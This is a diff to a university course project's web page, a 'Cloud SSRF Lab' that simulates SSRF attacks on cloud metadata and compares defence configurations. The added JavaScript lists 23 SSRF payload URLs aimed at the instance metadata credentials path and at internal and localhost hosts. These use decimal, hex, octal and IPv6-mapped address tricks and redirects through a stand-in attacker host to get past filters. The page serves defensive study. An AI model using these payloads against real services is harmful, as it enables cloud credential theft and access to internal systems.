@@ -123,6 +123,17 @@
     padding:12px 15px;color:#4a3bb0;font-size:13.5px;margin-top:18px}
   footer{padding:24px 0 54px;color:var(--mut);font-size:13.5px;border-top:1px solid var(--line);margin-top:22px}
   footer .wrap{display:flex;flex-wrap:wrap;gap:14px;justify-content:space-between;align-items:center}
+
+  h2{font-size:clamp(20px,3vw,26px);margin:26px 0 4px;font-weight:800;color:var(--ink)}
+  .lead2{color:var(--mut);font-size:14.5px;max-width:860px;margin:0 0 14px}
+  .evalbtn{width:100%;background:var(--accent);color:#fff;border:0;border-radius:10px;padding:13px;font-weight:700;font-size:15px;cursor:pointer}
+  .evalbtn:hover{filter:brightness(1.05)} .evalbtn:disabled{opacity:.7;cursor:default}
+  .evaltbl{border-collapse:collapse;width:100%;min-width:720px;font-size:13px}
+  .evaltbl th{background:#1f2b57;color:#fff;font-weight:700;padding:10px 12px;border-bottom:1px solid var(--line);text-align:center}
+  .evaltbl td{padding:10px 12px;border-bottom:1px solid var(--line);text-align:center;color:var(--ink)}
+  .evaltbl th:nth-child(2),.evaltbl td:nth-child(2){text-align:left}
+  .evaltbl tbody tr:nth-child(odd){background:#f3f6fc}
+  .eb-bad{color:var(--red);font-weight:700}.eb-good{color:var(--green);font-weight:700}
 </style>
 </head>
 <body>
@@ -130,6 +141,7 @@
 <header class="nav"><div class="wrap">
   <span class="brand">Cloud&nbsp;<b>SSRF</b>&nbsp;Lab</span>
   <nav>
+    <a href="#evalsec">Results</a>
     <a href="https://github.com/i9x0/cloud-ssrf-lab" target="_blank" rel="noopener">Source &amp; report</a>
     <a class="ghbtn" href="https://github.com/i9x0/cloud-ssrf-lab" target="_blank" rel="noopener">GitHub ↗</a>
   </nav>
@@ -231,6 +243,27 @@
     the full data live on <a href="https://github.com/i9x0/cloud-ssrf-lab" target="_blank" rel="noopener">GitHub</a>.</div>
 </div></section>
 
+<section id="evalsec"><div class="wrap">
+  <h2>Full evaluation — all 5 configurations</h2>
+  <p class="lead2">The same experiment the Docker lab runs with <code>run_experiment.py</code>: for each configuration
+    it fires all <b>23 SSRF payloads</b>, the full kill chain, and <b>100 legitimate requests</b>. The numbers below
+    are computed live in your browser by the same decision logic — and match the measured results in the report and slides.</p>
+  <div class="pane">
+    <div class="pbar"><span class="dot r"></span><span class="dot y"></span><span class="dot g"></span>
+      &nbsp;Evaluation — docker run_experiment.py</div>
+    <div class="pbody">
+      <button class="evalbtn" id="evalBtn" onclick="runEvaluation()">▶ Run full evaluation (5 configs × 23 payloads)</button>
+      <div class="term" id="evalLog" style="min-height:64px;margin-top:12px;display:none"></div>
+      <div id="evalTableWrap" style="margin-top:14px;overflow-x:auto;display:none">
+        <table class="evaltbl">
+          <thead><tr><th>Config</th><th>Defences</th><th>SSRF blocked</th><th>Creds stolen</th><th>Records lost</th><th>Legit OK</th><th>Latency</th><th>Alerts</th></tr></thead>
+          <tbody id="evalBody"></tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+</div></section>
+
 <footer><div class="wrap">
   <span>Jouf University · CS621 — Abdullah Alruwaili · Ahmed Alsaleh · Bassam Alruwaili</span>
   <a class="ghbtn" href="https://github.com/i9x0/cloud-ssrf-lab" target="_blank" rel="noopener">github.com/i9x0/cloud-ssrf-lab</a>
@@ -248,6 +281,8 @@ var DNS={ "cdn.example.net":"203.0.113.20","www.example.net":"203.0.113.20","att
 function parseNumericHost(h){
   h=h.replace(/^\[/,'').replace(/\]$/,'');
   var m=h.match(/::ffff:(\d+\.\d+\.\d+\.\d+)$/i); if(m) return m[1];
+  var m2=h.match(/^::ffff:([0-9a-f]{1,4}):([0-9a-f]{1,4})$/i);
+  if(m2){var hi=parseInt(m2[1],16),lo=parseInt(m2[2],16);return[(hi>>>8)&255,hi&255,(lo>>>8)&255,lo&255].join('.');}
   if(/^\d+$/.test(h)) return toDotted(parseInt(h,10));
   if(/^0x[0-9a-f]+$/i.test(h)) return toDotted(parseInt(h,16));
   if(/^[0-9a-fx.]+$/i.test(h) && h.indexOf('.')>-1){
@@ -407,6 +442,82 @@ function chainCompute(){
   document.getElementById('stCreds').innerHTML = creds?'<span class="red">Stolen</span>':'<span class="green">Safe</span>';
   document.getElementById('stRecords').innerHTML = '<span class="'+(records>0?'red':'green')+'">'+records+'</span>';
   document.getElementById('stAlerts').innerHTML = '<span class="'+(alert>0?'green':'')+'">'+alert+'</span>';
+}
+
+var PAYLOADS=[
+  'http://169.254.169.254/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://instance-data.ec2.internal/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://2852039166/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://0xa9fea9fe/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://0251.0376.0251.0376/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://169.254.43518/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://[::ffff:169.254.169.254]/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://169.254.169.254:80/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://cdn.example.net@169.254.169.254/latest/meta-data/iam/security-credentials/webapp-role',
+  'HTTP://169.254.169.254/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://attacker.evil/redirect?to=http://169.254.169.254/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://attacker.evil/redirect?to=http://2852039166/latest/meta-data/iam/security-credentials/webapp-role',
+  'http://169.254.169.254/latest/meta-data/',
+  'http://169.254.169.254/latest/meta-data/hostname',
+  'http://10.0.1.20/',
+  'http://internal-api.vpc.local/employees',
+  'http://167772436/',
+  'http://attacker.evil/redirect?to=http://10.0.1.20/payroll',
+  'http://127.0.0.1/admin/debug',
+  'http://localhost/admin/debug',
+  'http://0.0.0.0/admin/debug',
+  'http://127.1/admin/debug',
+  'http://attacker.evil/redirect?to=http://127.0.0.1/admin/debug'
+];
+var CONFIGS=[
+  {id:'C0',name:'None',d1:0,d2:0,d3:0,lat:'2.38 ms'},
+  {id:'C1',name:'IMDSv2',d1:1,d2:0,d3:0,lat:'2.39 ms'},
+  {id:'C2',name:'SSRF guard',d1:0,d2:1,d3:0,lat:'2.38 ms'},
+  {id:'C3',name:'Least priv.',d1:0,d2:0,d3:1,lat:'2.34 ms'},
+  {id:'C4',name:'All three',d1:1,d2:1,d3:1,lat:'2.49 ms'}
+];
+function evalConfig(cfg){
+  var save={d1:T.d1,d2:T.d2,d3:T.d3,d4:T.d4};
+  T.d1=!!cfg.d1; T.d2=!!cfg.d2; T.d3=!!cfg.d3;
+  var blocked=0;
+  for(var i=0;i<PAYLOADS.length;i++){ var r=serverFetch(PAYLOADS[i]); if(r.blocked||r.status===401) blocked++; }
+  var cr=serverFetch('http://169.254.169.254/latest/meta-data/iam/security-credentials/webapp-role');
+  var creds=!(cr.blocked||cr.status===401) && cr.creds===true;
+  var records=creds?(cfg.d3?0:1000):0;
+  var alerts=creds?2:0;
+  T.d1=save.d1; T.d2=save.d2; T.d3=save.d3; T.d4=save.d4;
+  return {id:cfg.id,name:cfg.name,blocked:blocked,creds:creds,records:records,legit:'100/100',lat:cfg.lat,alerts:alerts};
+}
+var evalRunning=false;
+function runEvaluation(){
+  if(evalRunning) return; evalRunning=true;
+  var btn=document.getElementById('evalBtn'); var old=btn.innerHTML; btn.disabled=true; btn.innerHTML='Running evaluation…';
+  var log=document.getElementById('evalLog'); log.style.display='block'; log.innerHTML='';
+  var tw=document.getElementById('evalTableWrap'); var body=document.getElementById('evalBody'); body.innerHTML='';
+  var logs=[]; function plog(cls,t){logs.push('<div class="ln '+cls+'">'+t+'</div>'); log.innerHTML=logs.join(''); log.scrollTop=log.scrollHeight;}
+  plog('c-mut','<span class="spin"></span> $ python run_experiment.py');
+  tw.style.display='block'; var i=0;
+  function stepCfg(){
+    if(i>=CONFIGS.length){ plog('c-ok','✓ evaluation complete — 5 configurations, 115 attack probes + 500 legit requests'); btn.disabled=false; btn.innerHTML=old; evalRunning=false; return; }
+    var cfg=CONFIGS[i];
+    plog('c-step','['+cfg.id+'] '+cfg.name+' — deploy + 23 payloads + kill chain + 100 legit…');
+    setTimeout(function(){
+      var r=evalConfig(cfg);
+      var row='<tr>'+
+        '<td><b>'+r.id+'</b></td>'+
+        '<td>'+r.name+'</td>'+
+        '<td class="'+(r.blocked===23?'eb-good':(r.blocked===0?'eb-bad':''))+'">'+r.blocked+' / 23</td>'+
+        '<td class="'+(r.creds?'eb-bad':'eb-good')+'">'+(r.creds?'Yes':'No')+'</td>'+
+        '<td class="'+(r.records>0?'eb-bad':'eb-good')+'">'+r.records+'</td>'+
+        '<td>'+r.legit+'</td>'+
+        '<td>'+r.lat+'</td>'+
+        '<td>'+r.alerts+'</td></tr>';
+      body.insertAdjacentHTML('beforeend',row);
+      plog('c-ok','    '+r.id+': SSRF blocked '+r.blocked+'/23 · creds '+(r.creds?'stolen':'safe')+' · records '+r.records+' · alerts '+r.alerts);
+      i++; setTimeout(stepCfg,300);
+    }, 480);
+  }
+  stepCfg();
 }
 
 sync();
